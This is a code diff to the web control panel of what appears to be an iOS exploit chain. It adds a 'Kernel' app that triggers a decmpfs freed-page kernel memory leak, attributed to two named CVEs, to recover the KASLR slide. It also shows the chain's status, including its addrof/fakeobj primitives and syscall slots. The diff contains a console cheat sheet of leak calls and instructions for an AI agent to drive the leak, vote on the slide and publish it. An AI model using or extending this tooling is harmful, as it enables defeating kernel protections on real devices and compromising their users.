@@ -94,15 +94,25 @@
   .pill::before { content: ""; width: 5px; height: 5px; border-radius: 50%; background: currentColor; opacity: 0.9; }
   .pill.live { background: rgba(48, 209, 88, 0.18); color: #6ff28f; }
   .pill.demo { background: rgba(255, 159, 10, 0.18); color: #ffc35c; }
-  .w-saddr {
+  .pill.off { background: rgba(255, 105, 97, 0.18); color: #ff8b85; }
+  .w-slides {
+    display: grid; grid-template-columns: auto minmax(0, 1fr);
+    column-gap: 8px; row-gap: 1px; align-items: baseline;
+    min-width: 0; margin: 0 0 3px; flex: 0 0 auto;
+  }
+  .w-slide-k {
+    font-size: 8px; font-weight: 700; letter-spacing: 0.07em;
+    color: rgba(255, 255, 255, 0.5); line-height: 1.15; white-space: nowrap;
+  }
+  .w-saddr, .w-kaslr-v {
     font-family: var(--mono); font-size: 17px; font-weight: 600;
-    letter-spacing: -0.01em; line-height: 1.25; margin: 0 0 3px;
+    letter-spacing: -0.01em; line-height: 1.25; margin: 0;
     white-space: nowrap; overflow: hidden; text-overflow: ellipsis;
-    text-shadow: 0 1px 4px rgba(0, 0, 0, 0.25); flex: 0 0 auto;
+    text-shadow: 0 1px 4px rgba(0, 0, 0, 0.25); min-width: 0;
   }
   .w-stats { display: grid; grid-template-columns: 1fr 1fr; gap: 3px 8px; flex: 0 0 auto; }
   .w-stat { min-width: 0; }
-  .w-stat .k { font-size: 8px; font-weight: 600; letter-spacing: 0.07em; text-transform: uppercase; color: var(--faint); line-height: 1.15; }
+  .w-stat .k { font-size: 8px; font-weight: 600; letter-spacing: 0.07em; text-transform: uppercase; color: rgba(255, 255, 255, 0.5); line-height: 1.15; }
   .w-stat .v { font-size: 11px; line-height: 1.2; font-weight: 650; font-variant-numeric: tabular-nums; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
   .w-boot {
     display: flex; align-items: center; gap: 5px; margin-top: 3px;
@@ -193,6 +203,7 @@
   .icon-exfil { background: linear-gradient(180deg, #ff7b8a 0%, #e0243c 52%, #8f0d20 100%); }
   .icon-browser { background: linear-gradient(180deg, #7ad7ff 0%, #2f8de4 52%, #14509e 100%); }
   .icon-coreipc { background: linear-gradient(180deg, #c09bff 0%, #7b55e8 52%, #40269e 100%); }
+  .icon-kernel { background: linear-gradient(180deg, #ffd36b 0%, #e09a1f 52%, #8b5406 100%); }
   .icon-snapshot { background: linear-gradient(180deg, #8be28b 0%, #2fae5a 52%, #116936 100%); }
   .icon-beacon { background: linear-gradient(180deg, #ffcf70 0%, #e08a13 52%, #8e4d05 100%); }
 
@@ -457,6 +468,51 @@
   .kv .k { color: var(--dim); flex: 0 0 auto; }
   .kv .v { text-align: right; word-break: break-all; font-weight: 550; }
   .kv .v.mono { font-size: 11.5px; }
+  .kaslr-slides {
+    margin-top: 8px; padding: 4px 6px; border: 1px solid rgba(255, 255, 255, 0.12);
+    border-radius: 10px; background: rgba(255, 255, 255, 0.06);
+    display: grid; grid-template-columns: auto minmax(0, 1fr);
+    column-gap: 6px; row-gap: 2px; align-items: baseline;
+  }
+  .kaslr-slides .k { color: var(--dim); font-size: 11.5px; line-height: 1.4; white-space: nowrap; }
+  .kaslr-slides .v { font-family: var(--mono); font-size: 12.5px; font-weight: 550; letter-spacing: -0.15px; word-break: normal; overflow-wrap: anywhere; min-width: 0; }
+  .kaslr-slides .v.copyable { cursor: pointer; }
+  .kaslr-slides .v.copyable:active { opacity: 0.65; }
+  .kaslr-slides .tiny { grid-column: 1 / -1; margin-top: 2px; }
+  .kaslr-slides .meta-item { white-space: nowrap; }
+  .kb-sec { margin-top: 14px; padding-top: 12px; border-top: 1px solid rgba(255, 255, 255, 0.09); }
+  .kb-sec-title { display: flex; align-items: baseline; justify-content: space-between; gap: 8px; margin: 0 0 7px; font-size: 11.5px; font-weight: 700; letter-spacing: 0.07em; text-transform: uppercase; color: rgba(255, 255, 255, 0.62); }
+  .kb-sec-title .tiny { font-weight: 500; letter-spacing: 0; text-transform: none; }
+  .kb-mode-row { display: flex; align-items: center; gap: 10px; margin: 8px 0 6px; }
+  .kb-mode-row label {
+    font-size: 10px; font-weight: 700; letter-spacing: 0.06em; text-transform: uppercase;
+    color: var(--dim); flex: 0 0 auto; white-space: nowrap;
+  }
+  .kb-mode-row select { flex: 1 1 auto; min-width: 0; padding: 8px 10px; font-size: 12px; border-radius: 10px; }
+  #kaslrModeDesc {
+    padding: 6px 8px; margin-bottom: 8px; border-radius: 8px;
+    border: 1px solid rgba(255, 255, 255, 0.08); background: rgba(0, 0, 0, 0.18);
+    font-family: var(--mono); font-size: 10.5px; line-height: 1.4; color: #cfdae6;
+  }
+  .kb-stats { display: grid; grid-template-columns: repeat(auto-fit, minmax(64px, 1fr)); gap: 5px; margin-top: 8px; }
+  .kb-stat { min-width: 0; padding: 5px 6px; border: 1px solid rgba(255, 255, 255, 0.1); border-radius: 8px; background: rgba(255, 255, 255, 0.045); }
+  .kb-stat .k { font-size: 9.5px; letter-spacing: 0.04em; text-transform: uppercase; color: rgba(255, 255, 255, 0.5); line-height: 1.2; }
+  .kb-stat .v { margin-top: 2px; font-size: 11px; font-weight: 650; word-break: break-all; }
+  .kb-paths .kv { padding: 6px 0; font-size: 11.5px; }
+  .kb-paths .kv .v { max-width: 72%; }
+  .kb-disk { margin-top: 9px; padding: 8px 9px; border: 1px solid rgba(255, 255, 255, 0.1); border-radius: 9px; background: rgba(255, 255, 255, 0.04); }
+  .kb-disk-head { display: flex; align-items: baseline; justify-content: space-between; gap: 8px; margin-bottom: 6px; font-size: 11.5px; color: var(--dim); }
+  .kb-disk-head .v { font-family: var(--mono); font-size: 11px; color: var(--ink); text-align: right; }
+  .kb-disk-bar { height: 8px; border-radius: 999px; background: rgba(255, 255, 255, 0.12); overflow: hidden; }
+  .kb-disk-fill { display: block; height: 100%; width: 0%; border-radius: 999px; background: #1f9d46; transition: width 180ms ease; }
+  .kb-disk-fill.warn { background: #ffd60a; }
+  .kb-disk-fill.crit { background: #ff453a; }
+  .kb-vote-result { margin-top: 8px; padding: 7px 9px; border: 1px solid rgba(255, 255, 255, 0.1); border-radius: 8px; background: rgba(0, 0, 0, 0.2); font-size: 11px; line-height: 1.4; color: var(--dim); word-break: break-word; }
+  .kb-vote-result.ok { color: #6ff28f; border-color: rgba(111, 242, 143, 0.35); }
+  .kb-vote-result.warn { color: #ffd60a; border-color: rgba(255, 214, 10, 0.35); }
+  .kb-cheat { margin-top: 14px; padding: 8px 10px; border: 1px solid rgba(255, 255, 255, 0.1); border-radius: 10px; background: rgba(0, 0, 0, 0.22); }
+  .kb-cheat summary { cursor: pointer; font-size: 11.5px; font-weight: 650; color: var(--dim); line-height: 1.35; }
+  .kb-cheat pre { margin: 7px 0 0; font-family: var(--mono); font-size: 10.5px; line-height: 1.5; color: #cfdae6; white-space: pre-wrap; word-break: break-word; }
 
   /* toast */
   .toast {
@@ -472,7 +528,7 @@
 
   @media (max-height: 740px) {
     .widget { height: 172px; padding: 10px 12px; }
-    .w-saddr { font-size: 16px; margin-bottom: 5px; }
+    .w-saddr, .w-kaslr-v { font-size: 16px; }
     .clock-time { font-size: 27px; }
     .clock-face { width: 68px; height: 68px; }
     .widgets { margin-bottom: 11px; }
@@ -486,7 +542,7 @@
   @media (max-width: 340px) {
     .home-main { padding-left: 12px; padding-right: 12px; }
     .icon { width: 52px; height: 52px; border-radius: 13px; }
-    .w-saddr { font-size: 15px; }
+    .w-saddr, .w-kaslr-v { font-size: 15px; }
   }
   @media (prefers-reduced-motion: reduce) {
     *, *::before, *::after { transition-duration: 0.01ms !important; animation-duration: 0.01ms !important; }
@@ -519,6 +575,7 @@
 }
 .ob-root .ob-top { display: flex; align-items: center; justify-content: space-between; gap: 8px; min-width: 0; }
 .ob-root .ob-top-left { display: flex; align-items: center; gap: 6px; flex-wrap: wrap; min-width: 0; }
+
 .ob-root .ob-prov { font-size: 10.5px; color: var(--muted); overflow-wrap: anywhere; }
 .ob-root .ob-mode-note { font-size: 10px; line-height: 1.4; color: var(--muted); margin: -2px 0 2px; overflow-wrap: anywhere; }
 .ob-root .flag {
@@ -635,12 +692,15 @@
           <span class="w-kicker">Chain Status</span>
           <span class="pill demo" id="wBadge">DEMO</span>
         </div>
-        <div class="w-saddr" id="wS" title="Boot slide S confirmed by the chain gate" aria-label="Boot slide S confirmed by the chain gate">0x1b7a4000</div>
+        <div class="w-slides" id="wSlides">
+          <span class="w-slide-k">DSC</span>
+          <span class="w-saddr" id="wS" title="Dyld shared cache slide (DSC slide) confirmed by the chain gate" aria-label="Dyld shared cache slide (DSC slide) confirmed by the chain gate">—</span>
+          <span class="w-slide-k">KASLR</span>
+          <span class="w-kaslr-v" id="wKaslr" title="Kernel KASLR slide — not calculated yet">—</span>
+        </div>
         <div class="w-stats">
-          <div class="w-stat" title="Validated native libc syscall slots (window.sys)"><div class="k">Slots</div><div class="v" id="wSlots">32</div></div>
-          <div class="w-stat" title="Slots that failed their boot-slide gate"><div class="k">Bad</div><div class="v" id="wBad">0</div></div>
           <div class="w-stat"><div class="k">Ready</div><div class="v" id="wReady">YES</div></div>
-          <div class="w-stat"><div class="k">Hold</div><div class="v" id="wUptime">00:11:30</div></div>
+          <div class="w-stat"><div class="k">Uptime</div><div class="v" id="wUptime">00:11:30</div></div>
         </div>
         <div class="w-boot" id="wBoot" data-state="demo" title="Boot draw verdict from local server /status (boot_mode)" aria-label="Boot draw verdict unavailable in standalone demo">
           <span class="w-boot-dot" aria-hidden="true"></span><span id="wBootText">BOOT N/A</span>
@@ -711,6 +771,10 @@
       <button class="app" type="button" data-app="settings" aria-label="Settings" title="Settings">
         <span class="icon icon-settings"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="3"/><path d="M19.4 15a1.65 1.65 0 0 0 .33 1.82l.06.06a2 2 0 0 1 0 2.83 2 2 0 0 1-2.83 0l-.06-.06a1.65 1.65 0 0 0-1.82-.33 1.65 1.65 0 0 0-1 1.51V21a2 2 0 0 1-2 2 2 2 0 0 1-2-2v-.09A1.65 1.65 0 0 0 9 19.4a1.65 1.65 0 0 0-1.82.33l-.06.06a2 2 0 0 1-2.83 0 2 2 0 0 1 0-2.83l.06-.06a1.65 1.65 0 0 0 .33-1.82 1.65 1.65 0 0 0-1.51-1H3a2 2 0 0 1-2-2 2 2 0 0 1 2-2h.09A1.65 1.65 0 0 0 4.6 9a1.65 1.65 0 0 0-.33-1.82l-.06-.06a2 2 0 0 1 0-2.83 2 2 0 0 1 2.83 0l.06.06a1.65 1.65 0 0 0 1.82.33H9a1.65 1.65 0 0 0 1-1.51V3a2 2 0 0 1 2-2 2 2 0 0 1 2 2v.09a1.65 1.65 0 0 0 1 1.51 1.65 1.65 0 0 0 1.82-.33l.06-.06a2 2 0 0 1 2.83 0 2 2 0 0 1 0 2.83l-.06.06a1.65 1.65 0 0 0-.33 1.82V9a1.65 1.65 0 0 0 1.51 1H21a2 2 0 0 1 2 2 2 2 0 0 1-2 2h-.09a1.65 1.65 0 0 0-1.51 1z"/></svg></span>
         <span class="label">Settings</span>
+      </button>
+      <button class="app" type="button" data-app="kernel" aria-label="Kernel" title="Kernel">
+        <span class="icon icon-kernel"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M12 3l7.5 4.3v8.6L12 21l-7.5-4.1V7.3z"/><path d="M12 8.2v7.6M8.5 10.2l7 3.6M15.5 10.2l-7 3.6"/></svg></span>
+        <span class="label">Kernel</span>
       </button>
     </section>
   </main>
@@ -825,7 +889,7 @@ var DEMO_TMP = "/private/var/mobile/Containers/Data/PluginKitPlugin/F59AB143-D37
 function demoStatus() {
   return {
     live: false, demo: true,
-    S: "0x1b7a4000", tb: "0x1710e2ca8", pf: "0x1710e2c80",
+    S: "—", tb: "0x1710e2ca8", pf: "0x1710e2c80",
     slots: DEMO_SLOTS.length, slotNames: DEMO_SLOTS.slice(), bad: 0,
     tmp: DEMO_TMP, chainReady: true, chainStatus: "held", stage: "restored",
     complete: true, completeSignal: "demo", autoShown: false,
@@ -836,8 +900,10 @@ function demoStatus() {
       addrof: "function", fakeobj: "function", retarget: "function", restorePtr: "function", sys: "object" },
     fbHook: true, fbMounted: false, logCount: 10,
     pageTitle: "c43-aim", href: "standalone preview (demo mode)",
+    kaslr: { ok: false, available: false, present: false, version: null, methods: [],
+      note: "standalone demo — no held page; sample data only" },
     uptimeMs: 690000 + (Date.now() - DEMO_START),
-    hostVersion: "2.0 (demo)"
+    hostVersion: "3.1 (demo)"
   };
 }
 function normalizeLive(r) {
@@ -864,6 +930,8 @@ function normalizeLive(r) {
     fbHook: !!r.fbHook, fbMounted: !!r.fbMounted,
     logCount: r.logCount == null ? 0 : r.logCount,
     info: r.info || null,
+    kaslr: r.kaslr || null,
+    boot_session: r.boot_session || (r.telemetry && r.telemetry.boot_session) || "",
     pageTitle: r.pageTitle || "", href: r.href || "",
     uptimeMs: Number(r.uptimeMs) || 0,
     hostVersion: r.hostVersion || "", error: r.error || null,
@@ -1018,7 +1086,7 @@ function refreshClockDeviceInfo(force) {
 var bootState = {
   mode: null, label: "BOOT N/A", state: "demo", inferred: false,
   title: "Standalone demo — live boot verdict comes from local server /status (boot_mode) on the held page",
-  boot: "", recovery: "", doc: "", runVerdict: "", fetchedAt: 0, busy: false
+  boot: "", bootSession: "", recovery: "", doc: "", runVerdict: "", fetchedAt: 0, busy: false
 };
 function bootLabel(mode) {
   var m = String(mode == null ? "" : mode).toLowerCase();
@@ -1077,7 +1145,7 @@ function refreshBootUI() {
     bootState = {
       mode: null, label: "BOOT N/A", state: "demo", inferred: false,
       title: "Standalone demo — live boot verdict comes from local server /status (boot_mode) on the held page",
-      boot: "", recovery: "", doc: "", runVerdict: "", fetchedAt: Date.now(), busy: false
+      boot: "", bootSession: "", recovery: "", doc: "", runVerdict: "", fetchedAt: Date.now(), busy: false
     };
     renderBootUI();
     return;
@@ -1101,13 +1169,13 @@ function refreshBootUI() {
         bootState = {
           mode: "unknown", label: fallbackRes.label, state: fallbackRes.state, inferred: true,
           title: "Boot inferred GOOD from " + fallbackRes.reason + " — /status unavailable (" + why + ") and server boot_mode=unknown (no uc1/pe stage beacons in this manual roll)",
-          boot: "", recovery: "", doc: "", runVerdict: "", fetchedAt: Date.now(), busy: false
+          boot: "", bootSession: "", recovery: "", doc: "", runVerdict: "", fetchedAt: Date.now(), busy: false
         };
       } else {
         bootState = {
           mode: "unknown", label: "BOOT UNKNOWN", state: "unknown", inferred: false,
           title: "Boot draw verdict unavailable from /status (" + why + ") — not inferred",
-          boot: "", recovery: "", doc: "", runVerdict: "", fetchedAt: Date.now(), busy: false
+          boot: "", bootSession: "", recovery: "", doc: "", runVerdict: "", fetchedAt: Date.now(), busy: false
         };
       }
       renderBootUI();
@@ -1128,10 +1196,13 @@ function refreshBootUI() {
       title = "Boot draw verdict from /status boot_mode=" + mode + (extra.length ? " · " + extra.join(" · ") : "") +
         " (preflight/beacon verdict, not inferred from this page)";
     }
+    var bootSession = j.boot_session ||
+      (j.telemetry && j.telemetry.boot_session) || "";
     bootState = {
       mode: mode, label: res.label, state: res.state, inferred: res.inferred,
       title: title,
-      boot: j.boot || "", recovery: j.recovery || "", doc: j.doc || "",
+      boot: j.boot || "", bootSession: String(bootSession || ""),
+      recovery: j.recovery || "", doc: j.doc || "",
       runVerdict: j.run_verdict || "", fetchedAt: Date.now(), busy: false
     };
     renderBootUI();
@@ -1142,18 +1213,17 @@ function refreshBootUI() {
 function refreshStatusUI() {
   var st = readStatus();
   lastStatus = st;
-  var sEl = $("wS"), slotsEl = $("wSlots"), badEl = $("wBad"),
+  var sEl = $("wS"),
       readyEl = $("wReady"), upEl = $("wUptime"), footEl = $("wFoot"),
       badge = $("wBadge");
   if (sEl) {
-    sEl.textContent = st.S || "—";
-    var sTip = "Boot slide S confirmed by the chain gate" + (st.S ? " (" + st.S + ")" : "") +
+    var dscTxt = fmtHex8(st.S || "—");
+    sEl.textContent = dscTxt;
+    var sTip = "Dyld shared cache slide (DSC slide) confirmed by the chain gate" + (st.S ? " (" + dscTxt + ")" : "") +
       (st.live ? "" : " · sample value in standalone demo");
     sEl.title = sTip;
     sEl.setAttribute("aria-label", sTip);
   }
-  if (slotsEl) slotsEl.textContent = String(st.slots);
-  if (badEl) badEl.textContent = String(st.bad);
   if (readyEl) readyEl.textContent = st.chainReady ? "YES" : "NO";
   if (upEl) upEl.textContent = fmtUptime(st.uptimeMs);
   if (badge) {
@@ -1167,9 +1237,12 @@ function refreshStatusUI() {
       ? ((st.chainStatus || "held") + (st.stage ? " · " + st.stage : "") + " · " + st.sysMethodCount + " calls")
       : "sample data · standalone demo";
     if (isHosted() && tf && !tf.ok && tf.note) foot = "TF: " + tf.note;
+    footEl.setAttribute("data-base-foot", foot);
     footEl.textContent = foot;
   }
   refreshClockDeviceInfo();
+  refreshKaslrWidget();
+  if (activeApp === "kernel") updateKaslrSlideUI();
   if (activeApp === "settings") updateSettingsState(st);
 }
 
@@ -1182,7 +1255,8 @@ var APP_TITLES = {
   sys: "Syscalls",
   browser: "Browser",
   coreipc: "CoreIPC",
-  settings: "Settings"
+  settings: "Settings",
+  kernel: "Kernel"
 };
 
 function stopAppTimers() {
@@ -1289,6 +1363,7 @@ function renderApp(id) {
   else if (id === "browser") renderBrowser();
   else if (id === "coreipc") renderCoreIPC();
   else if (id === "settings") renderDevice();
+  else if (id === "kernel") renderKernel();
 }
 function afterAppOpen(id) {
   if (id === "log") afterLog();
@@ -1298,6 +1373,7 @@ function afterAppOpen(id) {
   else if (id === "browser") afterBrowser();
   else if (id === "coreipc") afterCoreIPC();
   else if (id === "settings") afterDevice();
+  else if (id === "kernel") afterKernel();
 }
 
 /* ---- Native Files: launch the embedded file browser directly (no stub app view) ---- */
@@ -1447,7 +1523,7 @@ function updateSettingsState(st) {
   html += kvRow("Auto-show", st.autoShown ? "opened by completion watcher" : (st.live ? "watcher / manual" : "n/a (standalone)"));
   html += kvRow("Chain ready", st.chainReady ? "true" : "false");
   html += kvRow("Status / stage", (st.chainStatus || "—") + " · " + (st.stage || "—"));
-  html += kvRow("Slide S", st.S, true);
+  html += kvRow("DSC slide (S)", fmtHex8(st.S), true);
   html += kvRow("Syscall slots / bad", String(st.slots) + " / " + String(st.bad));
   html += kvRow("Gate", st.gate ? "__pg.g = 1" : "not armed");
   html += kvRow("Boot", bootState.label + (bootState.mode && bootState.mode !== "unknown" ? " (" + bootState.mode + ")" : "") + (bootState.recovery ? " · recovery " + bootState.recovery : ""));
@@ -1456,6 +1532,15 @@ function updateSettingsState(st) {
   html += kvRow("Primitives", primTxt, true);
   if (hlpTxt) html += kvRow("Page helpers", hlpTxt, true);
   html += kvRow("window.sys", st.sysPresent ? (st.sysMethodCount + " methods") : "absent");
+  var ks = st.kaslr || null;
+  var ksAvail = !!(ks && (ks.available === true || ks.ok === true || ks.present === true));
+  var ksTxt = !st.live ? "n/a (standalone demo)" :
+    (ksAvail ? ("present" + (ks.version ? " · v" + ks.version : "") +
+      " · " + (Array.isArray(ks.methods) ? ks.methods.length : 0) + " methods")
+      : (ks && ks.note ? ks.note : "absent (inject native-call/sys_extras.js)"));
+  html += kvRow("KASLR (sys.kaslr)", ksTxt);
+  var krec = getSavedKaslr();
+  html += kvRow("KASLR slide (in memory)", krec ? (slideHex(krec.slide) + " · " + krec.votes + " votes" + (krec.runnerUpVotes != null ? " · runner-up " + krec.runnerUpVotes : "") + (krec.demo ? " · demo" : "")) : "—", true);
   html += kvRow("File browser hook", st.fbHook ? ("present" + (st.fbMounted ? " · mounted" : "")) : "unavailable");
   html += kvRow("Log lines", String(st.logCount));
   html += kvRow("Uptime", fmtUptime(st.uptimeMs));
@@ -2088,6 +2173,2127 @@ function renderSys() {
 function afterSys() {
   var st = $("sysStatus");
   if (st) st.innerHTML = primStatusHTML();
+}
+
+/* ---------- Kernel app: decmpfs leak lab (sys.kaslr) ----------
+   Interactive exercise of the decmpfs freed-page leak: LZFSE
+   (CVE-2026-132470, default) and LZBITMAP (CVE-2026-113910), plus its
+   primitives.  Explicit button clicks only:
+   nothing native runs on render, app open, or manual refresh.  The full
+   JS-console primitives (window.sys.kaslr, sys.errno, sys.b2, ...) are
+   untouched and remain available through the Console app / Web Inspector.
+   The slide display is wired to window.kaslrSlide / window.setKaslrSlide
+   (no web storage, no polling; setter updates the UI immediately). */
+var kaslrBusy = false;
+var kaslrMode = "lzfse";
+var KASLR_UI_MODES = {
+  lzfse: {
+    id: "lzfse", name: "LZFSE", cve: "CVE-2026-132470", type: 11,
+    xattrBytes: 58, plain: 698,
+    desc: "LZFSE inline (type 11) · 58-byte xattr · 698-byte plaintext prefix"
+  },
+  lzbitmap: {
+    id: "lzbitmap", name: "LZBITMAP", cve: "CVE-2026-113910", type: 13,
+    xattrBytes: 370, plain: 0,
+    desc: "LZBITMAP inline (type 13) · 370-byte xattr · no plaintext prefix (period-0 self-copy)"
+  }
+};
+function normKaslrUiMode(v) {
+  if (v == null || v === "") return "lzfse";
+  var s = String(v).trim().toLowerCase().replace(/[-_]/g, "");
+  return KASLR_UI_MODES[s] ? s : null;
+}
+function kaslrUiModeInfo(v) {
+  var id = normKaslrUiMode(v);
+  return id ? KASLR_UI_MODES[id] : KASLR_UI_MODES.lzfse;
+}
+function updateKaslrModeUI() {
+  var m = kaslrUiModeInfo(kaslrMode);
+  var el = $("kaslrModeDesc");
+  if (el) el.textContent = m.desc;
+}
+function doKaslrModeChange() {
+  var el = $("kaslrMode");
+  var id = normKaslrUiMode(el && el.value);
+  if (!id) return;
+  kaslrMode = id;
+  updateKaslrModeUI();
+  var m = kaslrUiModeInfo(id);
+  out("kaslrOut", "decmpfs bug selected: " + m.name + " (" + m.cve +
+    ") — next draw uses type " + m.type + " / " + m.xattrBytes +
+    "-byte xattr (no auto-run).");
+}
+var kaslrSession = null;
+var kaslrPaths = { root: null, tmp: null };
+var kaslrErrnoCache = null;
+var kaslrDemoSeq = 0;
+var kaslrDeriveBusy = false;
+var kaslrDeriveLast = null;
+var kaslrWordBag = null;
+var KASLR_DERIVE_EXPECT = {
+  kernel_uuid: "99771081-F0A2-3AA5-A97F-3A3FCEE987C3",
+  encoding: "delta-varint-gzip-base64",
+  pointer_encoding: "delta-varint-gzip-base64",
+  slide_align: 0x4000,
+  nslides: 262144,
+  candidate_count: 884774,
+  pointer_count: 143033,
+  text_exec_base: "0xfffffe0008504000"
+};
+var KASLR_DERIVE_HUNT_MAX_SAMPLES = 300;
+var KASLR_DERIVE_HUNT_ATTEMPTS = 2;
+var KASLR_DERIVE_HUNT_TIMEOUT_MS = 90000;
+var KASLR_HELP_METHODS = ["gates", "containerPath", "uniquePath", "openFile",
+  "mkstempFile", "openSession", "sampleOn", "setXattr", "setCompressed",
+  "fstat", "readOnce", "closeFd", "closeFds", "ftruncateFd", "truncatePath",
+  "unlinkPath", "analyze", "one", "run", "dataPtr", "hexOf", "bytesOfHex"];
+var KASLR_CONSOLE_SNIPPETS = [
+  "// Agent workflow: connect to the held page, drive leak/hunt + vote (KASLR.md), then publish",
+  "// Manual leak / collect returns (decmpfs freed-page trigger; mode defaults to lzfse)",
+  "sys.kaslr.gates()  // B2 gates + constants + modes/defaultMode",
+  "sys.kaslr.containerPath()  // PluginKit container root",
+  "sys.kaslr.one({unlink:true, returnBytes:true})  // one fresh temp-file sample (LZFSE default)",
+  "sys.kaslr.one({mode:'lzbitmap', unlink:true, returnBytes:true})  // CVE-2026-113910 LZBITMAP mode",
+  "sys.kaslr.one({mode:'lzfse', unlink:true, returnBytes:true})  // CVE-2026-132470 LZFSE mode (default)",
+  "sys.kaslr.MODES; sys.kaslr.DEFAULT_MODE; sys.kaslr.xattrForMode('lzbitmap')  // 370-byte blob",
+  "var s = sys.kaslr.openSession({prefix:'ncksess'}); s.path; s.fd",
+  "sys.kaslr.sampleOn(s, {returnBytes:true})  // reuse session; ~1.4 MB/sample",
+  "sys.kaslr.sampleOn(s, {returnBytes:true, mode:'lzbitmap'})  // per-sample mode override",
+  "sys.kaslr.run(16, {maxMs:15000, keep:true, mode:'lzfse'})  // reused-session batch",
+  "var v = sys.kaslr.state.view; sys.kaslr.analyze(v, {mode:'lzfse'})  // stats + frame chains + bandLos",
+  "sys.kaslr.dataPtr(v); sys.kaslr.hexOf(v, 64); sys.kaslr.bytesOfHex('00ff…')",
+  "// Low-level temp-file / xattr / fd helpers",
+  "var p = sys.kaslr.uniquePath({prefix:'ncksess'}).path; sys.kaslr.mkstempFile({prefix:'ncksess'})",
+  "var f = sys.kaslr.openFile(p); sys.kaslr.setXattr(f.fd, {}); sys.kaslr.setCompressed(f.fd)",
+  "sys.kaslr.fstat(f.fd); sys.kaslr.readOnce(f.fd, {}); sys.kaslr.closeFd(f.fd); sys.kaslr.closeFds(f.fds)",
+  "sys.kaslr.ftruncateFd(f.fd, 1); sys.kaslr.truncatePath(p, 1)  // pressure/temp cleanup",
+  "sys.kaslr.unlinkPath(p)  // sandbox may deny unlink (EPERM)",
+  "// Publish the verified current-boot slide (memory only; numeric slide, no dsc)",
+  "window.setKaslrSlide({slide: 0x…, votes: 0, runnerUpVotes: 0, runnerUpSlide: 0x…, boot: '<BootSessionID>', wordCount: 0, chainCount: 0})  // values from current boot only",
+  "window.kaslrSlide = {slide: 0x…, votes: 0, boot: '<BootSessionID>'}  // memory only",
+  "// Diagnostics / raw B2",
+  "sys.errno(); sys.errnoName(28)  // static libsystem _errno after failed B2 calls",
+  "sys.b2.gates(); sys.b2.call('writev', {...})",
+  "sys.help().kaslr; sys.help().errno",
+  "// Full methods: gates, containerPath, uniquePath, openFile, mkstempFile, openSession, sampleOn, setXattr, setCompressed, fstat, readOnce, closeFd, closeFds, ftruncateFd, truncatePath, unlinkPath, analyze, one, run, dataPtr, hexOf, bytesOfHex"
+];
+function kbStatBox(id, label) {
+  return '<div class="kb-stat"><div class="k">' + esc(label) +
+    '</div><div class="v mono" id="' + id + '">—</div></div>';
+}
+function renderKernel() {
+  var hosted = isHosted();
+  var cheat = KASLR_CONSOLE_SNIPPETS.join("\n");
+  $("appContent").innerHTML =
+    '<div class="card" id="kaslrCard">' +
+      '<div class="row between"><h2 style="margin:0">Kernel · decmpfs leak lab</h2><span class="pill demo" id="kaslrBadge">…</span></div>' +
+      '<div class="tiny" id="kaslrStatus" style="margin-top:6px">checking…</div>' +
+      '<div class="tiny" id="kaslrAgentHint" style="margin-top:6px"><b>Agent-driven:</b> have your agent connect to this held page, drive the leak / fresh-file hunt and vote from console (<span class="mono">KASLR.md</span>), then publish the current-boot slide with <span class="mono">window.setKaslrSlide({slide: 0x…, votes: 0, runnerUpVotes: 0, runnerUpSlide: 0x…, boot: \'&lt;BootSessionID&gt;\', wordCount: 0, chainCount: 0})</span>. Verify BOOT first; fresh good boot is best. Manual controls below are for debugging only — this page does not hunt or vote on its own.</div>' +
+      '<div class="kb-sec" id="kaslrResult">' +
+        '<div class="kb-sec-title">Slide</div>' +
+        '<div class="kaslr-slides" id="kaslrSlides">' +
+          '<span class="k" title="Dyld shared cache slide">DSC</span><span class="v mono copyable" id="kaslrDsc" role="button" tabindex="0" title="Dyld shared cache slide — tap to copy">—</span>' +
+          '<span class="k">KASLR</span><span class="v mono copyable" id="kaslrSlideVal" role="button" tabindex="0" title="Kernel KASLR slide — tap to copy">—</span>' +
+          '<span class="k" title="BootSessionID">BOOT</span><span class="v mono copyable" id="kaslrBootVal" role="button" tabindex="0" title="BootSessionID — tap to copy">—</span>' +
+          '<div class="tiny" id="kaslrSlideMeta">—</div>' +
+        '</div>' +
+        '<div class="tiny" id="kaslrResultHint" style="margin-top:6px">Published by an agent via <span class="mono">window.setKaslrSlide</span>. Verify BOOT matches the current BootSessionID — a reboot invalidates the slide.</div>' +
+      '</div>' +
+      '<div class="kb-sec" id="kaslrStep1">' +
+        '<div class="kb-sec-title">Decmpfs leak test <span class="tiny">manual · single debug draw</span></div>' +
+        '<div class="tiny">Manual single debug draw for the decmpfs freed-page leak: fresh temp file → sets com.apple.decmpfs xattr → sets UF_COMPRESSED → fstat → pread 64 KiB → analyze. Choose <b>LZFSE (CVE-2026-132470)</b> or <b>LZBITMAP (CVE-2026-113910)</b>; both use the same inline decmpfs / UPL page path. Real B2 calls; ~1.4 MB WebContent footprint. A single draw usually has no chain returns.</div>' +
+        '<div class="kb-mode-row">' +
+          '<label for="kaslrMode">Bug / decoder</label>' +
+          '<select id="kaslrMode" aria-label="decmpfs bug">' +
+            '<option value="lzfse" selected>LZFSE (CVE-2026-132470)</option>' +
+            '<option value="lzbitmap">LZBITMAP (CVE-2026-113910)</option>' +
+          '</select>' +
+        '</div>' +
+        '<div id="kaslrModeDesc">LZFSE inline (type 11) · 58-byte xattr · 698-byte plaintext prefix</div>' +
+        '<div class="btnrow">' +
+          '<button class="btn gray" id="kaslrOne" type="button" title="sys.kaslr.one({mode: selection, unlink:true, returnBytes:true}) — one debug temp-file draw">Run one debug leak draw</button>' +
+        '</div>' +
+        '<div class="kb-stats" id="kaslrStats">' +
+          '<div class="kb-stat"><div class="k">Samples</div><div class="v mono" id="kaslrStatSamples">—</div></div>' +
+          '<div class="kb-stat"><div class="k">Nonzero</div><div class="v mono" id="kaslrStatNonzero">—</div></div>' +
+          '<div class="kb-stat"><div class="k">Foreign</div><div class="v mono" id="kaslrStatForeign">—</div></div>' +
+          '<div class="kb-stat"><div class="k">Chain pages</div><div class="v mono" id="kaslrStatChainPages">—</div></div>' +
+          '<div class="kb-stat"><div class="k">Chain best</div><div class="v mono" id="kaslrStatChainBest">—</div></div>' +
